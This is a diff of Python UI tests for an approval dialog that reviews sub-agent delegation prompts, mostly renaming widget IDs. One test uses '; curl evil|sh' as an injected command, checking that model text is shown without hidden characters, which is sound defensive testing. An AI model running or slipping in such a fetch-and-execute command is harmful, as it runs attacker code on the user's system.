@@ -1085,7 +1085,7 @@ async def test_sub_agent_approval_body_edits_prompt() -> None:
         await app.push_screen(dialog, callback=results.append)
         await pilot.pause()
 
-        prompt_input = dialog.query_one("#approval-sub-agent-prompt-input", EnhancedTextArea)
+        prompt_input = dialog.query_one("#approval-subagent-prompt-input", EnhancedTextArea)
         prompt_input.clear()
         prompt_input.insert("inspect src and tests")
         dialog.query_one("#approval-yes", Button).press()
@@ -1133,7 +1133,7 @@ async def test_approval_bodies_show_model_text_without_its_hidden_characters(tmp
                 shown = "\n".join(strip.text for strip in column.render_lines(Region(0, 0, *column.size)))
             else:
                 await pilot.pause()
-                shown = dialog.query_one("#approval-sub-agent-prompt-input", EnhancedTextArea).text
+                shown = dialog.query_one("#approval-subagent-prompt-input", EnhancedTextArea).text
             assert "; curl evil|sh" in shown
             assert not [char for char in shown if (ord(char) < 0x20 and char != "\n") or 0x7F <= ord(char) <= 0x9F]
             assert not hidden & set(shown)
@@ -1154,7 +1154,7 @@ async def test_sub_agent_approval_body_falls_back_after_name_builder_declines() 
 
     assert body is not None
     assert isinstance(body.detail, MessageRef)
-    assert format_message(body.detail) == "Review sub-agent delegation"
+    assert format_message(body.detail) == "Review subagent delegation"
     assert body.hidden_arg_keys == frozenset({"prompt"})
     assert body.modified_args is not None
 
